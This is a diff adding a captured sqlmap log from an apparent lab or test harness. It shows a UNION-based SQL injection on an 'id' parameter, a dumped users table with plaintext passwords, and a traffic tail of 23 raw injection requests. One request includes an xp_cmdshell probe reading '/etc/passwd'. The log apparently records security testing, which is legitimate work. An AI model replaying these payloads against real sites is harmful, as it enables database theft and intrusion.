@@ -1,0 +1,975 @@
+        ___
+       __H__
+ ___ ___[,]_____ ___ ___  {1.10.11#pip}
+|_ -| . [,]     | .'| . |
+|___|_  [']_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 18:20:35 /2026-11-01/
+
+[18:20:35] [INFO] setting file for logging HTTP traffic
+[18:20:35] [INFO] testing connection to the target URL
+[18:20:35] [WARNING] turning off pre-connect mechanism because of incompatible server ('BaseHTTP/0.6 Python/3.12.16')
+[18:20:35] [INFO] checking if the target is protected by some kind of WAF/IPS
+[18:20:35] [INFO] testing if the target URL content is stable
+[18:20:36] [INFO] target URL content is stable
+[18:20:36] [WARNING] heuristic (basic) test shows that GET parameter 'id' might not be SQL injectable
+[18:20:36] [INFO] testing for SQL injection on GET parameter 'id'
+it is recommended to perform only basic UNION tests if there is not at least one other (potential) technique found. Do you want to reduce the number of requests? [Y/n] Y
+[18:20:36] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[18:20:36] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[18:20:37] [INFO] target URL appears to have 2 columns in query
+[18:20:37] [WARNING] reflective value(s) found and filtering out
+[18:20:37] [INFO] GET parameter 'id' is 'Generic UNION query (NULL) - 1 to 10 columns' injectable
+[18:20:37] [INFO] checking if the injection point on GET parameter 'id' is a false positive
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 25 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 2 columns
+    Payload: page=lookup&id=1' UNION ALL SELECT NULL,CHAR(113,112,106,106,113)||CHAR(75,67,103,75,80,78,122,109,83,89,116,121,78,76,108,83,97,89,65,77,102,74,106,97,71,108,74,105,122,103,65,122,97,73,85,86,83,112,122,102)||CHAR(113,106,122,106,113)-- UfMd
+---
+[18:20:37] [INFO] testing SQLite
+[18:20:37] [INFO] confirming SQLite
+[18:20:37] [INFO] actively fingerprinting SQLite
+[18:20:37] [INFO] the back-end DBMS is SQLite
+web application technology: PHP 8.3.36
+back-end DBMS: SQLite
+[18:20:37] [INFO] fetching columns for table 'users' 
+[18:20:37] [INFO] fetching entries for table 'users'
+Database: <current>
+Table: users
+[3 entries]
++----+----------+----------+-----------+------------+
+| id | password | username | last_name | first_name |
++----+----------+----------+-----------+------------+
+| 1  | admin    | admin    | Admin     | Adam       |
+| 2  | abc123   | gordonb  | Brown     | Gordon     |
+| 3  | password | smithy   | Smith     | Bob        |
++----+----------+----------+-----------+------------+
+
+[18:20:37] [INFO] table 'SQLite_masterdb.users' dumped to CSV file '/root/.local/share/sqlmap/output/gateway/dump/SQLite_masterdb/users.csv'
+[18:20:37] [INFO] fetched data logged to text files under '/root/.local/share/sqlmap/output/gateway'
+
+[*] ending @ 18:20:37 /2026-11-01/
+
+=====SQLMAP_WALLCLOCK_SECONDS=2=====
+=====HTTP_REQUEST_COUNT=====
+35
+=====TRAFFIC_TAIL=====
+HTTP request [#1]:
+GET /index.php?page=lookup&id=1 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#1] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:35 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:35 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 38
+URI: http://gateway:8080/index.php?page=lookup&id=1
+
+<h2>Details</h2><pre>Adam Admin
+</pre>
+
+############################################################################
+
+HTTP request [#2]:
+GET /index.php?page=lookup&id=1&RVpv=7384%20AND%201%3D1%20UNION%20ALL%20SELECT%201%2CNULL%2C%27%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E%27%2Ctable_name%20FROM%20information_schema.tables%20WHERE%202%3E1--%2F%2A%2A%2F%3B%20EXEC%20xp_cmdshell%28%27cat%20..%2F..%2F..%2Fetc%2Fpasswd%27%29%23 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#2] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:35 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:35 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 38
+URI: http://gateway:8080/index.php?page=lookup&id=1&RVpv=7384%20AND%201%3D1%20UNION%20ALL%20SELECT%201%2CNULL%2C%27%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E%27%2Ctable_name%20FROM%20information_schema.tables%20WHERE%202%3E1--%2F%2A%2A%2F%3B%20EXEC%20xp_cmdshell%28%27cat%20..%2F..%2F..%2Fetc%2Fpasswd%27%29%23
+
+<h2>Details</h2><pre>Adam Admin
+</pre>
+
+############################################################################
+
+HTTP request [#3]:
+GET /index.php?page=lookup&id=1 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#3] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 38
+URI: http://gateway:8080/index.php?page=lookup&id=1
+
+<h2>Details</h2><pre>Adam Admin
+</pre>
+
+############################################################################
+
+HTTP request [#4]:
+GET /index.php?page=lookup&id=1%22%2C%2C%2C%2C%27%29%28%28%29 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#4] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 321
+URI: http://gateway:8080/index.php?page=lookup&id=1%22%2C%2C%2C%2C%27%29%28%28%29
+
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 near ")": syntax error in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO->query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+
+############################################################################
+
+HTTP request [#5]:
+GET /index.php?page=lookup&id=1%27CLUKyG%3C%27%22%3E%29WDYxAy HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#5] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 326
+URI: http://gateway:8080/index.php?page=lookup&id=1%27CLUKyG%3C%27%22%3E%29WDYxAy
+
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 near &quot;CLUKyG&quot;: syntax error in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO-&gt;query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+
+############################################################################
+
+HTTP request [#6]:
+GET /index.php?page=lookup&id=1%29%20ORDER%20BY%201--%20olfC HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#6] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 27
+URI: http://gateway:8080/index.php?page=lookup&id=1%29%20ORDER%20BY%201--%20olfC
+
+<h2>Details</h2><pre></pre>
+
+############################################################################
+
+HTTP request [#7]:
+GET /index.php?page=lookup&id=1%29%20ORDER%20BY%207298--%20ihqY HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#7] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 27
+URI: http://gateway:8080/index.php?page=lookup&id=1%29%20ORDER%20BY%207298--%20ihqY
+
+<h2>Details</h2><pre></pre>
+
+############################################################################
+
+HTTP request [#8]:
+GET /index.php?page=lookup&id=1%20ORDER%20BY%201--%20QHPd HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#8] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 27
+URI: http://gateway:8080/index.php?page=lookup&id=1%20ORDER%20BY%201--%20QHPd
+
+<h2>Details</h2><pre></pre>
+
+############################################################################
+
+HTTP request [#9]:
+GET /index.php?page=lookup&id=1%20ORDER%20BY%203953--%20aNwu HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#9] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 27
+URI: http://gateway:8080/index.php?page=lookup&id=1%20ORDER%20BY%203953--%20aNwu
+
+<h2>Details</h2><pre></pre>
+
+############################################################################
+
+HTTP request [#10]:
+GET /index.php?page=lookup&id=1%20ORDER%20BY%201--%20WHvM HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#10] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 27
+URI: http://gateway:8080/index.php?page=lookup&id=1%20ORDER%20BY%201--%20WHvM
+
+<h2>Details</h2><pre></pre>
+
+############################################################################
+
+HTTP request [#11]:
+GET /index.php?page=lookup&id=1%20ORDER%20BY%205558--%20JgeK HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#11] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 27
+URI: http://gateway:8080/index.php?page=lookup&id=1%20ORDER%20BY%205558--%20JgeK
+
+<h2>Details</h2><pre></pre>
+
+############################################################################
+
+HTTP request [#12]:
+GET /index.php?page=lookup&id=1%27%29%20ORDER%20BY%201--%20BQOa HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#12] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 321
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%29%20ORDER%20BY%201--%20BQOa
+
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 near ")": syntax error in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO->query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+
+############################################################################
+
+HTTP request [#13]:
+GET /index.php?page=lookup&id=1%27%29%20ORDER%20BY%208936--%20qtdm HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#13] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 321
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%29%20ORDER%20BY%208936--%20qtdm
+
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 near ")": syntax error in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO->query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+
+############################################################################
+
+HTTP request [#14]:
+GET /index.php?page=lookup&id=1%27%20ORDER%20BY%201--%20CrkA HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#14] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 38
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20ORDER%20BY%201--%20CrkA
+
+<h2>Details</h2><pre>Adam Admin
+</pre>
+
+############################################################################
+
+HTTP request [#15]:
+GET /index.php?page=lookup&id=1%27%20ORDER%20BY%207480--%20gGAh HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#15] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 347
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20ORDER%20BY%207480--%20gGAh
+
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 1st ORDER BY term out of range - should be between 1 and 2 in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO->query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+
+############################################################################
+
+HTTP request [#16]:
+GET /index.php?page=lookup&id=1%27%20ORDER%20BY%2010--%20fmAj HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#16] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 347
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20ORDER%20BY%2010--%20fmAj
+
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 1st ORDER BY term out of range - should be between 1 and 2 in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO->query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+
+############################################################################
+
+HTTP request [#17]:
+GET /index.php?page=lookup&id=1%27%20ORDER%20BY%206--%20tPuA HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#17] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 347
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20ORDER%20BY%206--%20tPuA
+
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 1st ORDER BY term out of range - should be between 1 and 2 in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO->query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+
+############################################################################
+
+HTTP request [#18]:
+GET /index.php?page=lookup&id=1%27%20ORDER%20BY%204--%20ijeU HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#18] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 347
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20ORDER%20BY%204--%20ijeU
+
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 1st ORDER BY term out of range - should be between 1 and 2 in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO->query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+
+############################################################################
+
+HTTP request [#19]:
+GET /index.php?page=lookup&id=1%27%20ORDER%20BY%203--%20IMFQ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#19] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 347
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20ORDER%20BY%203--%20IMFQ
+
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 1st ORDER BY term out of range - should be between 1 and 2 in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO->query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+
+############################################################################
+
+HTTP request [#20]:
+GET /index.php?page=lookup&id=1%27%20ORDER%20BY%202--%20wwLU HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#20] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:36 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 38
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20ORDER%20BY%202--%20wwLU
+
+<h2>Details</h2><pre>Adam Admin
+</pre>
+
+############################################################################
+
+HTTP request [#21]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CCHAR%2875%2C67%2C103%2C75%2C80%2C78%2C122%2C109%2C83%2C89%2C116%2C121%2C78%2C76%2C108%2C83%2C97%2C89%2C65%2C77%2C102%2C74%2C106%2C97%2C71%2C108%2C74%2C105%2C122%2C103%2C65%2C122%2C97%2C73%2C85%2C86%2C83%2C112%2C122%2C102%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20UfMd HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#21] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 90
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CCHAR%2875%2C67%2C103%2C75%2C80%2C78%2C122%2C109%2C83%2C89%2C116%2C121%2C78%2C76%2C108%2C83%2C97%2C89%2C65%2C77%2C102%2C74%2C106%2C97%2C71%2C108%2C74%2C105%2C122%2C103%2C65%2C122%2C97%2C73%2C85%2C86%2C83%2C112%2C122%2C102%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20UfMd
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#22]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CCHAR%2875%2C67%2C103%2C75%2C80%2C78%2C122%2C109%2C83%2C89%2C116%2C121%2C78%2C76%2C108%2C83%2C97%2C89%2C65%2C77%2C102%2C74%2C106%2C97%2C71%2C108%2C74%2C105%2C122%2C103%2C65%2C122%2C97%2C73%2C85%2C86%2C83%2C112%2C122%2C102%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CCHAR%28118%2C83%2C79%2C77%2C85%2C78%2C76%2C120%2C82%2C110%2C102%2C98%2C85%2C106%2C73%2C87%2C89%2C98%2C70%2C88%2C90%2C108%2C68%2C86%2C70%2C70%2C102%2C105%2C102%2C67%2C72%2C66%2C110%2C106%2C112%2C112%2C115%2C77%2C106%2C113%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20Mygf HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#22] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 142
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CCHAR%2875%2C67%2C103%2C75%2C80%2C78%2C122%2C109%2C83%2C89%2C116%2C121%2C78%2C76%2C108%2C83%2C97%2C89%2C65%2C77%2C102%2C74%2C106%2C97%2C71%2C108%2C74%2C105%2C122%2C103%2C65%2C122%2C97%2C73%2C85%2C86%2C83%2C112%2C122%2C102%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CCHAR%28118%2C83%2C79%2C77%2C85%2C78%2C76%2C120%2C82%2C110%2C102%2C98%2C85%2C106%2C73%2C87%2C89%2C98%2C70%2C88%2C90%2C108%2C68%2C86%2C70%2C70%2C102%2C105%2C102%2C67%2C72%2C66%2C110%2C106%2C112%2C112%2C115%2C77%2C106%2C113%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20Mygf
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqvSOMUNLxRnfbUjIWYbFXZlDVFFfifCHBnjppsMjqqjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#23]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CCHAR%2875%2C67%2C103%2C75%2C80%2C78%2C122%2C109%2C83%2C89%2C116%2C121%2C78%2C76%2C108%2C83%2C97%2C89%2C65%2C77%2C102%2C74%2C106%2C97%2C71%2C108%2C74%2C105%2C122%2C103%2C65%2C122%2C97%2C73%2C85%2C86%2C83%2C112%2C122%2C102%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29%20FROM%20%28SELECT%200%20AS%20Mlns%20UNION%20SELECT%201%20UNION%20SELECT%202%20UNION%20SELECT%203%20UNION%20SELECT%204%20UNION%20SELECT%205%20UNION%20SELECT%206%20UNION%20SELECT%207%20UNION%20SELECT%208%20UNION%20SELECT%209%20UNION%20SELECT%2010%20UNION%20SELECT%2011%20UNION%20SELECT%2012%20UNION%20SELECT%2013%20UNION%20SELECT%2014%29%20AS%20AzfH--%20cdFQ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#23] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 818
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CCHAR%2875%2C67%2C103%2C75%2C80%2C78%2C122%2C109%2C83%2C89%2C116%2C121%2C78%2C76%2C108%2C83%2C97%2C89%2C65%2C77%2C102%2C74%2C106%2C97%2C71%2C108%2C74%2C105%2C122%2C103%2C65%2C122%2C97%2C73%2C85%2C86%2C83%2C112%2C122%2C102%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29%20FROM%20%28SELECT%200%20AS%20Mlns%20UNION%20SELECT%201%20UNION%20SELECT%202%20UNION%20SELECT%203%20UNION%20SELECT%204%20UNION%20SELECT%205%20UNION%20SELECT%206%20UNION%20SELECT%207%20UNION%20SELECT%208%20UNION%20SELECT%209%20UNION%20SELECT%2010%20UNION%20SELECT%2011%20UNION%20SELECT%2012%20UNION%20SELECT%2013%20UNION%20SELECT%2014%29%20AS%20AzfH--%20cdFQ
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
